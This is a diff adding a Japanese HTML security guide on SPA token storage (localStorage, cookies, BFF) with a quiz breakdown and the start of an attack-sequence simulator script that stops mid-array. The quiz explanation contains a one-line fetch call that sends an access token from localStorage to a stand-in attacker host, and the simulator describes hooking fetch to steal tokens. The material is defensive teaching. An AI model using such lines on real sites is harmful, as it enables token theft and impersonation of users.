@@ -1,0 +1,804 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SPAでのトークン保存リスク完全ガイド — localStorage vs Cookie vs BFF</title>
+  <script src="https://www.gstatic.com/antigravity/web/dev/tailwindcss.min.js"></script>
+  <style>
+    body {
+      background-color: var(--background, #020617);
+      color: var(--foreground, #f1f5f9);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Hiragino Kaku Gothic ProN", "Noto Sans JP", sans-serif;
+    }
+  </style>
+</head>
+<body class="bg-[var(--background,#020617)] text-[var(--foreground,#f1f5f9)] antialiased m-0 p-0">
+  <div class="mx-auto max-w-4xl px-4 py-6 sm:px-6 sm:py-8 space-y-6">
+
+    <!-- Header -->
+    <header class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6">
+      <div class="flex flex-wrap items-center gap-2 text-xs font-semibold text-[var(--primary,#818cf8)]">
+        <span class="rounded-full border border-[var(--border,#334155)] px-2.5 py-0.5">OAuth 2.0 / SPA セキュリティ</span>
+        <span class="rounded-full border border-[var(--border,#334155)] px-2.5 py-0.5 text-[var(--muted-foreground,#94a3b8)]">キャッチアップ資料</span>
+      </div>
+      <h1 class="mt-3 text-xl sm:text-2xl font-bold tracking-tight">
+        ブラウザ（SPA）でのトークン保存リスク完全ガイド
+      </h1>
+      <p class="mt-2 text-sm leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+        なぜ <code class="rounded bg-[var(--background,#020617)] px-1.5 py-0.5 font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> へのトークン保存が危険視されるのか？
+        <strong>XSS と CSRF の非対称性</strong>から、実務で推奨される <strong>BFF + HttpOnly Cookie</strong> までを一気に整理します。
+      </p>
+    </header>
+
+    <!-- 0. まず押さえる基本用語とブラウザの保存場所 -->
+    <section class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6 space-y-5">
+      <div>
+        <h2 class="text-base font-bold">0. 前提知識：ブラウザの保存場所と基本用語</h2>
+        <p class="mt-1 text-xs text-[var(--muted-foreground,#94a3b8)]">
+          リスクを理解する前に、「ブラウザのどこにデータを置けるのか」と登場する用語を整理します。
+        </p>
+      </div>
+
+      <!-- ブラウザ内のデータ保存場所 -->
+      <div>
+        <h3 class="text-xs font-bold text-[var(--primary,#818cf8)] mb-2.5">ブラウザ内の「データ保存場所」</h3>
+        <div class="overflow-x-auto">
+          <table class="w-full min-w-[600px] border-collapse text-left text-xs">
+            <thead>
+              <tr class="border-b border-[var(--border,#1e293b)] text-[var(--muted-foreground,#94a3b8)]">
+                <th class="py-2 pr-3 font-semibold">保存場所</th>
+                <th class="py-2 px-3 font-semibold">イメージ</th>
+                <th class="py-2 px-3 font-semibold">いつ消えるか</th>
+                <th class="py-2 px-3 font-semibold">JSから読めるか</th>
+                <th class="py-2 pl-3 font-semibold">サーバーへ自動送信</th>
+              </tr>
+            </thead>
+            <tbody class="divide-y divide-[var(--border,#1e293b)]">
+              <tr>
+                <td class="py-2.5 pr-3 font-mono font-bold">localStorage</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">PCに保存される「半永久的なメモ帳」</td>
+                <td class="py-2.5 px-3 text-[var(--warning,#fbbf24)]">明示的に消すまでずっと残る</td>
+                <td class="py-2.5 px-3 font-semibold text-[var(--error,#f87171)]">読める</td>
+                <td class="py-2.5 pl-3 text-[var(--muted-foreground,#94a3b8)]">されない</td>
+              </tr>
+              <tr>
+                <td class="py-2.5 pr-3 font-mono font-bold">sessionStorage</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">「今開いているタブ限定」のメモ帳</td>
+                <td class="py-2.5 px-3 text-[var(--success,#34d399)]">タブを閉じると消える</td>
+                <td class="py-2.5 px-3 font-semibold text-[var(--error,#f87171)]">読める</td>
+                <td class="py-2.5 pl-3 text-[var(--muted-foreground,#94a3b8)]">されない</td>
+              </tr>
+              <tr>
+                <td class="py-2.5 pr-3 font-mono font-bold">Cookie（通常）</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">サーバーとやり取りする「付箋」</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">設定した有効期限まで</td>
+                <td class="py-2.5 px-3 font-semibold text-[var(--error,#f87171)]">読める</td>
+                <td class="py-2.5 pl-3 font-semibold text-[var(--warning,#fbbf24)]">自動で送られる</td>
+              </tr>
+              <tr>
+                <td class="py-2.5 pr-3 font-mono font-bold text-[var(--primary,#818cf8)]">HttpOnly Cookie</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]"><strong>JSから見られない鍵付き</strong>の「付箋」</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">設定した有効期限まで</td>
+                <td class="py-2.5 px-3 font-semibold text-[var(--success,#34d399)]">読めない</td>
+                <td class="py-2.5 pl-3 font-semibold text-[var(--warning,#fbbf24)]">自動で送られる</td>
+              </tr>
+              <tr>
+                <td class="py-2.5 pr-3 font-bold">インメモリ（JS変数）</td>
+                <td class="py-2.5 px-3 text-[var(--muted-foreground,#94a3b8)]">プログラム実行中だけの一時メモリ</td>
+                <td class="py-2.5 px-3 text-[var(--success,#34d399)]">リロード／閉じると消える</td>
+                <td class="py-2.5 px-3 text-[var(--warning,#fbbf24)]">変数スコープ次第</td>
+                <td class="py-2.5 pl-3 text-[var(--muted-foreground,#94a3b8)]">されない</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- 基本用語集 -->
+      <div>
+        <h3 class="text-xs font-bold text-[var(--primary,#818cf8)] mb-2.5">このテーマで登場する基本用語</h3>
+        <div class="grid grid-cols-1 gap-2.5 sm:grid-cols-2 text-xs">
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold">SPA（Single Page Application）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              ReactやVueなどで作られる、ブラウザ上のJavaScriptが主役となって画面を切り替えるWebアプリ。ブラウザ上のJSが裏でAPIを叩いてJSONを受け取り描画する。
+            </p>
+          </div>
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold">オリジン（Origin）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">https://example.com:443</code> のような「通信方式＋ドメイン＋ポート」の組。ブラウザはこの単位で <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> などを隔離して守る。
+            </p>
+          </div>
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold text-[var(--error,#f87171)]">XSS（クロスサイトスクリプティング）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              アプリのバグを突いて被害者のブラウザ上で攻撃者のJSを実行させる攻撃。攻撃JSも同じオリジン権限で動くため <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> を読めてしまう。
+            </p>
+          </div>
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold text-[var(--error,#f87171)]">サードパーティJS / npm侵害</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              自サイトに埋め込んだ外部タグ（解析・広告等）や外部npmパッケージが悪意あるコードに改ざんされること。同じオリジン上で動くため <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> にアクセスできる。
+            </p>
+          </div>
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold text-[var(--warning,#fbbf24)]">CSRF（クロスサイトリクエストフォージェリ）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              ログイン中に罠サイトを踏ませ、裏から正規サイトへ勝手にリクエストを送らせる攻撃。<strong>Cookieは自動送信される</strong>ため標的になるが、<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> は自動送信されない。
+            </p>
+          </div>
+          <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3">
+            <div class="font-bold text-[var(--success,#34d399)]">BFF（Backend for Frontend）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              SPA専用の「窓口サーバー」を1枚裏に置く設計。トークンをブラウザに置かずBFF側で預かり、ブラウザとは <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">HttpOnly Cookie</code> で安全にやり取りする。
+            </p>
+          </div>
+        </div>
+      </div>
+
+      <!-- 深掘り：そもそも HttpOnly Cookie とは？ -->
+      <div class="rounded-xl border border-[var(--primary,#6366f1)]/40 bg-[var(--background,#020617)] p-4 space-y-3">
+        <div>
+          <h3 class="text-xs font-bold text-[var(--primary,#818cf8)]">深掘り：そもそも「HttpOnly Cookie」って何？</h3>
+          <p class="mt-1 text-xs leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            サーバーがブラウザへ Cookie を渡すときのレスポンスヘッダー（<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">Set-Cookie</code>）に、<strong>「これは HTTP 通信専用（HttpOnly）だから、JavaScript からは絶対に見せないでね」</strong>というフラグを付けた Cookie のことです。
+          </p>
+        </div>
+
+        <div class="rounded-lg border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-3 font-mono text-xs overflow-x-auto text-[var(--code-foreground,#c7d2fe)]">
+          Set-Cookie: session_id=xyz987; <span class="text-[var(--success,#34d399)] font-bold">HttpOnly</span>; <span class="text-[var(--primary,#818cf8)] font-bold">Secure</span>; <span class="text-[var(--warning,#fbbf24)] font-bold">SameSite=Lax</span>; Path=/
+        </div>
+
+        <div class="grid grid-cols-1 gap-2.5 sm:grid-cols-3 text-xs">
+          <div class="rounded-lg border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-3">
+            <div class="font-mono font-bold text-[var(--success,#34d399)]">HttpOnly（XSS対策）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">document.cookie</code> から中身を読めなくする。ブラウザ自体は中身を知っているので、サーバーへのHTTPリクエスト時だけ裏で自動添付する。
+            </p>
+          </div>
+          <div class="rounded-lg border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-3">
+            <div class="font-mono font-bold text-[var(--primary,#818cf8)]">Secure（盗聴対策）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              暗号化された <strong>HTTPS 通信のときだけ</strong> Cookie を送信する。平文の HTTP 通信でうっかり盗聴されるのを防ぐ。
+            </p>
+          </div>
+          <div class="rounded-lg border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-3">
+            <div class="font-mono font-bold text-[var(--warning,#fbbf24)]">SameSite（CSRF対策）</div>
+            <p class="mt-1 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+              外部サイト（罠サイト）からのクロスサイト送信時に Cookie を付けないよう制御する（<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">Lax</code> または <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">Strict</code>）。
+            </p>
+          </div>
+        </div>
+
+        <!-- SameSite: Strict vs Lax vs None -->
+        <div class="border-t border-[var(--border,#1e293b)] pt-3">
+          <div class="text-xs font-bold text-[var(--warning,#fbbf24)] mb-2">SameSite 属性の違い（Strict / Lax / None）</div>
+          <div class="overflow-x-auto">
+            <table class="w-full min-w-[540px] border-collapse text-left text-xs">
+              <thead>
+                <tr class="border-b border-[var(--border,#1e293b)] text-[var(--muted-foreground,#94a3b8)]">
+                  <th class="py-1.5 pr-3 font-semibold">設定値</th>
+                  <th class="py-1.5 px-3 font-semibold">外部リンクからのGET遷移</th>
+                  <th class="py-1.5 px-3 font-semibold">外部サイトからのPOST(CSRF)</th>
+                  <th class="py-1.5 pl-3 font-semibold">特徴・使い分け</th>
+                </tr>
+              </thead>
+              <tbody class="divide-y divide-[var(--border,#1e293b)]">
+                <tr>
+                  <td class="py-2 pr-3 font-mono font-bold text-[var(--success,#34d399)]">Strict</td>
+                  <td class="py-2 px-3 text-[var(--error,#f87171)] font-semibold">送らない</td>
+                  <td class="py-2 px-3 text-[var(--success,#34d399)] font-semibold">送らない（遮断）</td>
+                  <td class="py-2 pl-3 text-[var(--muted-foreground,#94a3b8)]">最も堅牢だが、SNS・メールのリンクやOAuthリダイレクト直後でも未ログイン扱いになりUXが落ちやすい。</td>
+                </tr>
+                <tr>
+                  <td class="py-2 pr-3 font-mono font-bold text-[var(--primary,#818cf8)]">Lax（標準）</td>
+                  <td class="py-2 px-3 text-[var(--success,#34d399)] font-semibold">送る（許可）</td>
+                  <td class="py-2 px-3 text-[var(--success,#34d399)] font-semibold">送らない（遮断）</td>
+                  <td class="py-2 pl-3 text-[var(--muted-foreground,#94a3b8)]"><strong>実務のデフォルト推奨。</strong>リンク遷移やOAuthコールバックは通しつつ、裏POSTによるCSRFを防げる。</td>
+                </tr>
+                <tr>
+                  <td class="py-2 pr-3 font-mono font-bold text-[var(--warning,#fbbf24)]">None</td>
+                  <td class="py-2 px-3 text-[var(--warning,#fbbf24)]">送る</td>
+                  <td class="py-2 px-3 text-[var(--error,#f87171)] font-semibold">送る（要注意）</td>
+                  <td class="py-2 pl-3 text-[var(--muted-foreground,#94a3b8)]">別ドメインAPIへCookieを送りたい時のみ使用（<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">Secure</code>必須＋厳格なCSRFトークン対策が必要）。</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 1. 結論ファースト（3つの核心） -->
+    <section class="grid grid-cols-1 gap-3 sm:grid-cols-3">
+      <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-4">
+        <div class="text-xs font-bold text-[var(--error,#f87171)]">核心 ①：JSから丸見え</div>
+        <h2 class="mt-1 text-sm font-bold">XSS 1発で即・全窃取</h2>
+        <p class="mt-1.5 text-xs leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+          <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage.getItem()</code> は同一オリジン上の<strong>あらゆるJavaScript</strong>から読めます。XSSや侵害されたnpmライブラリが1つあるだけでトークンが抜かれます。
+        </p>
+      </div>
+      <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-4">
+        <div class="text-xs font-bold text-[var(--warning,#fbbf24)]">核心 ②：消えずに残る</div>
+        <h2 class="mt-1 text-sm font-bold">永続化＝漏洩窓が広い</h2>
+        <p class="mt-1.5 text-xs leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+          タブやブラウザを閉じてもディスクに残り続けます。インメモリ（JS変数）と違い、時間が経ってから攻撃コードが動いても残存トークンを回収されます。
+        </p>
+      </div>
+      <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-4">
+        <div class="text-xs font-bold text-[var(--success,#34d399)]">核心 ③：Cookieとの混同注意</div>
+        <h2 class="mt-1 text-sm font-bold">自動送信されるのはCookie</h2>
+        <p class="mt-1.5 text-xs leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+          <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> はHTTPリクエストに<strong>自動添付されません</strong>（ゆえにCSRFには強い）。自動送信でCSRFの標的になるのは <strong>Cookie</strong> 側の性質です。
+        </p>
+      </div>
+    </section>
+
+    <!-- 2. インタラクティブ攻撃シミュレーター（シーケンス図付き） -->
+    <section class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6">
+      <div class="flex flex-col gap-3 sm:flex-row sm:items-center sm:justify-between border-b border-[var(--border,#1e293b)] pb-4">
+        <div>
+          <h2 class="text-base font-bold">攻撃シナリオ別シーケンス・シミュレーター</h2>
+          <p class="mt-0.5 text-xs text-[var(--muted-foreground,#94a3b8)]">
+            「攻撃シナリオ」と「保存方式」を切り替えて、トークンがどこで盗まれる／守られるかの流れを確認できます
+          </p>
+        </div>
+        <div id="scenario-tabs" class="flex flex-wrap gap-1.5">
+          <button type="button" data-scenario="xss" class="scenario-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            ① XSS攻撃
+          </button>
+          <button type="button" data-scenario="supply" class="scenario-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            ② 外部JS/npm侵害
+          </button>
+          <button type="button" data-scenario="csrf" class="scenario-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            ③ CSRF攻撃
+          </button>
+          <button type="button" data-scenario="close" class="scenario-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            ④ タブを閉じた後
+          </button>
+        </div>
+      </div>
+
+      <!-- Scenario Explanation Banner -->
+      <div id="scenario-desc" class="mt-4 rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3.5 text-xs leading-relaxed"></div>
+
+      <!-- Storage Selector Pills (Synced with cards below) -->
+      <div class="mt-4 flex flex-wrap items-center gap-2">
+        <span class="text-xs font-semibold text-[var(--muted-foreground,#94a3b8)]">図で見る保存方式：</span>
+        <div id="storage-tabs" class="flex flex-wrap gap-1.5">
+          <button type="button" data-storage="localStorage" class="storage-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            localStorage
+          </button>
+          <button type="button" data-storage="memory" class="storage-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            インメモリ（JS変数）
+          </button>
+          <button type="button" data-storage="bff" class="storage-btn rounded-lg border border-[var(--border,#334155)] px-3 py-1.5 text-xs font-semibold transition cursor-pointer">
+            BFF + HttpOnly Cookie
+          </button>
+        </div>
+      </div>
+
+      <!-- Sequence Diagram Container -->
+      <div class="mt-3 rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3 sm:p-4">
+        <div id="sequence-header" class="mb-3 flex flex-wrap items-center justify-between gap-2 text-xs"></div>
+        <div id="sequence-diagram" class="w-full overflow-x-auto"></div>
+      </div>
+
+      <!-- 3 Storage Outcome Cards (Clickable to switch diagram) -->
+      <div id="scenario-cards" class="mt-4 grid grid-cols-1 gap-3 sm:grid-cols-3"></div>
+    </section>
+
+    <!-- 3. 保存方式の比較表 -->
+    <section class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6">
+      <h2 class="text-base font-bold">ブラウザ内トークン保存方式の徹底比較</h2>
+      <p class="mt-1 text-xs text-[var(--muted-foreground,#94a3b8)]">
+        「何に強くて、何に弱いか」のトレードオフを一望できます。
+      </p>
+
+      <div class="mt-4 overflow-x-auto">
+        <table class="w-full min-w-[600px] border-collapse text-left text-xs">
+          <thead>
+            <tr class="border-b border-[var(--border,#1e293b)] text-[var(--muted-foreground,#94a3b8)]">
+              <th class="py-2.5 pr-3 font-semibold">保存方式</th>
+              <th class="py-2.5 px-3 font-semibold">JSから読めるか</th>
+              <th class="py-2.5 px-3 font-semibold">XSS耐性</th>
+              <th class="py-2.5 px-3 font-semibold">CSRF耐性</th>
+              <th class="py-2.5 px-3 font-semibold">タブ終了後</th>
+              <th class="py-2.5 pl-3 font-semibold">実務での評価</th>
+            </tr>
+          </thead>
+          <tbody class="divide-y divide-[var(--border,#1e293b)]">
+            <tr>
+              <td class="py-3 pr-3 font-mono font-bold">localStorage</td>
+              <td class="py-3 px-3 text-[var(--error,#f87171)] font-semibold">読める</td>
+              <td class="py-3 px-3 text-[var(--error,#f87171)] font-semibold">× 弱い（即窃取）</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)] font-semibold">◎ 強い（手動送信）</td>
+              <td class="py-3 px-3 text-[var(--warning,#fbbf24)]">永続的に残る</td>
+              <td class="py-3 pl-3 text-[var(--muted-foreground,#94a3b8)]">機密トークン保存は非推奨</td>
+            </tr>
+            <tr>
+              <td class="py-3 pr-3 font-mono font-bold">sessionStorage</td>
+              <td class="py-3 px-3 text-[var(--error,#f87171)] font-semibold">読める</td>
+              <td class="py-3 px-3 text-[var(--error,#f87171)] font-semibold">× 弱い（即窃取）</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)] font-semibold">◎ 強い（手動送信）</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)]">タブ終了で消滅</td>
+              <td class="py-3 pl-3 text-[var(--muted-foreground,#94a3b8)]">localStorageよりマシだがXSSで抜かれる</td>
+            </tr>
+            <tr>
+              <td class="py-3 pr-3 font-bold">インメモリ（JS変数）</td>
+              <td class="py-3 px-3 text-[var(--warning,#fbbf24)] font-semibold">スコープ次第</td>
+              <td class="py-3 px-3 text-[var(--warning,#fbbf24)] font-semibold">△ 中（抽出は難化）</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)] font-semibold">◎ 強い（手動送信）</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)]">リロードで消滅</td>
+              <td class="py-3 pl-3 text-[var(--muted-foreground,#94a3b8)]">純粋SPAなら現実的（リロード対策が必要）</td>
+            </tr>
+            <tr>
+              <td class="py-3 pr-3 font-bold text-[var(--primary,#818cf8)]">BFF + HttpOnly Cookie</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)] font-semibold">読めない</td>
+              <td class="py-3 px-3 text-[var(--success,#34d399)] font-semibold">◎ 強い（隔離）</td>
+              <td class="py-3 px-3 text-[var(--warning,#fbbf24)] font-semibold">△ 要対策（SameSite等）</td>
+              <td class="py-3 px-3 text-[var(--muted-foreground,#94a3b8)]">Cookie期限に依存</td>
+              <td class="py-3 pl-3 font-semibold text-[var(--success,#34d399)]">現在のSPA認証の推奨構成</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- 4. 問題の選択肢を1つずつ解剖 -->
+    <section class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6">
+      <h2 class="text-base font-bold">問題の選択肢を1つずつ解剖</h2>
+      <p class="mt-1 text-xs text-[var(--muted-foreground,#94a3b8)]">
+        「SPAでトークンを <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> に保存する懸念点」の4択を振り返ります。
+      </p>
+
+      <div class="mt-4 space-y-2.5 text-xs">
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3.5">
+          <div class="flex items-center justify-between gap-2">
+            <span class="font-bold">A. XSS脆弱性が1箇所でもあると、攻撃者のJSからトークンを直接読み出して外部送信できる</span>
+            <span class="shrink-0 rounded-full border border-[var(--border,#334155)] px-2 py-0.5 font-bold text-[var(--success,#34d399)]">正解（懸念あり）</span>
+          </div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">fetch('https://evil.example/?t=' + localStorage.getItem('access_token'))</code> の1行でトークンが抜かれ、攻撃者は別端末からなりすまし可能になります。
+          </p>
+        </div>
+
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3.5">
+          <div class="flex items-center justify-between gap-2">
+            <span class="font-bold">B. 同一オリジン上で動作するサードパーティJS（解析タグや侵害されたnpm等）からも読み取れる</span>
+            <span class="shrink-0 rounded-full border border-[var(--border,#334155)] px-2 py-0.5 font-bold text-[var(--success,#34d399)]">正解（懸念あり）</span>
+          </div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            自前のコードにXSSがなくても、読み込んだ外部スクリプト（広告・チャットウィジェット・サプライチェーン攻撃を受けたnpmパッケージ）は同じオリジン権限で動くため、<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> にアクセスできます。
+          </p>
+        </div>
+
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3.5">
+          <div class="flex items-center justify-between gap-2">
+            <span class="font-bold">C. クロスサイトリクエスト時にもブラウザが自動でヘッダーに添付するため、CSRF攻撃の標的になりやすい</span>
+            <span class="shrink-0 rounded-full border border-[var(--border,#334155)] px-2 py-0.5 font-bold text-[var(--error,#f87171)]">不正解（Cookieの性質！）</span>
+          </div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            <strong>ここが一番のひっかけポイント！</strong> ブラウザが自動でリクエストに添付するのは <strong>Cookie</strong> です。<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> の値はJSで明示的に <code class="font-mono text-[var(--code-foreground,#c7d2fe)]">Authorization: Bearer ...</code> ヘッダーに載せない限り送信されないため、むしろCSRFには強いです。
+          </p>
+        </div>
+
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-3.5">
+          <div class="flex items-center justify-between gap-2">
+            <span class="font-bold">D. タブやブラウザを閉じても永続化されるため、インメモリ保持に比べて漏洩時の影響ウィンドウが広がる</span>
+            <span class="shrink-0 rounded-full border border-[var(--border,#334155)] px-2 py-0.5 font-bold text-[var(--success,#34d399)]">正解（懸念あり）</span>
+          </div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            ログアウトし忘れた共有PCや、後日XSSを踏んだケースでも古いリフレッシュトークン等がディスク上に残っているため、攻撃に成功する時間幅（影響ウィンドウ）が広がります。
+          </p>
+        </div>
+      </div>
+    </section>
+
+    <!-- 5. 実務での設計判断ガイド -->
+    <section class="rounded-2xl border border-[var(--border,#1e293b)] bg-[var(--card,#0f172a)] p-5 sm:p-6">
+      <h2 class="text-base font-bold">実務ではどう設計する？（判断の軸）</h2>
+      <div class="mt-4 grid grid-cols-1 gap-3 sm:grid-cols-2 text-xs">
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-4">
+          <div class="font-bold text-[var(--primary,#818cf8)]">推奨①：BFF + HttpOnly Cookie パターン</div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            Next.js等のサーバー層（BFF）にトークンを閉じ込め、ブラウザには <strong>HttpOnly / Secure / SameSite=Lax(or Strict)</strong> のセッションCookieだけを渡す。
+          </p>
+          <ul class="mt-2 list-disc pl-4 space-y-1 text-[var(--muted-foreground,#94a3b8)]">
+            <li>XSSが起きてもトークン自体は窃取されない</li>
+            <li>Cookieを使うため、<strong>SameSite属性＋CSRFトークン</strong>等のCSRF対策をセットで行う</li>
+          </ul>
+        </div>
+
+        <div class="rounded-xl border border-[var(--border,#1e293b)] bg-[var(--background,#020617)] p-4">
+          <div class="font-bold text-[var(--warning,#fbbf24)]">現実解②：純粋SPA（BFFを置けない場合）</div>
+          <p class="mt-1.5 leading-relaxed text-[var(--muted-foreground,#94a3b8)]">
+            静的ホスティングのみでBFFを立てられない場合は、<code class="font-mono text-[var(--code-foreground,#c7d2fe)]">localStorage</code> を避けて次を組み合わせる。
+          </p>
+          <ul class="mt-2 list-disc pl-4 space-y-1 text-[var(--muted-foreground,#94a3b8)]">
+            <li>Access Token は<strong>インメモリ（JSクロージャ内）</strong>に保持し短命化（5〜15分）</li>
+            <li>Refresh Token Rotation（再利用検知）＋ 厳格な CSP ヘッダーでXSSを予防</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+  </div>
+
+  <script>
+    const SCENARIOS = {
+      xss: {
+        title: "① XSS攻撃（攻撃者のJSが1行だけ実行された場合）",
+        detail: "入力フォームの不備などから、被害者のブラウザ上で攻撃者のJavaScriptコードが実行されたケース。",
+        storages: {
+          localStorage: {
+            name: "localStorage",
+            badge: "危険：即窃取",
+            status: "error",
+            body: "localStorage.getItem() で Access Token も Refresh Token も丸ごと外部へ送信され、攻撃者が別端末から永続的になりすまし可能。",
+            actors: ["攻撃者サーバー", "ブラウザ上の攻撃JS", "localStorage", "正規API"],
+            steps: [
+              { from: 0, to: 1, label: "1. XSSで攻撃JSを注入・実行", tone: "danger" },
+              { from: 1, to: 2, label: "2. localStorage.getItem('token')", tone: "danger" },
+              { from: 2, to: 1, label: "3. 生のトークンをそのまま返却！", tone: "danger", dashed: true },
+              { from: 1, to: 0, label: "4. fetch()で攻撃者サーバーへ送信", tone: "danger" },
+              { from: 0, to: 3, label: "5. 奪ったトークンで別端末から不正アクセス", tone: "danger" }
+            ]
+          },
+          memory: {
+            name: "インメモリ（JS変数）",
+            badge: "注意：悪用リスクあり",
+            status: "warning",
+            body: "クロージャ内に隠せば直接読み出しは難しくなるが、攻撃JSが同じページ内でAPIへfetchしたり、関数フックで奪う余地は残る。",
+            actors: ["攻撃者サーバー", "ブラウザ上の攻撃JS", "JSクロージャ(メモリ)", "正規API"],
+            steps: [
+              { from: 0, to: 1, label: "1. XSSで攻撃JSを注入・実行", tone: "danger" },
+              { from: 1, to: 2, label: "2. 直接アクセスを試みる → 参照不可", tone: "safe" },
+              { from: 1, to: 2, label: "3. window.fetch をフックして通信を盗聴", tone: "warning" },
+              { from: 2, to: 3, label: "4. 通常のAPI通信時に Authorization ヘッダー露出", tone: "warning" },
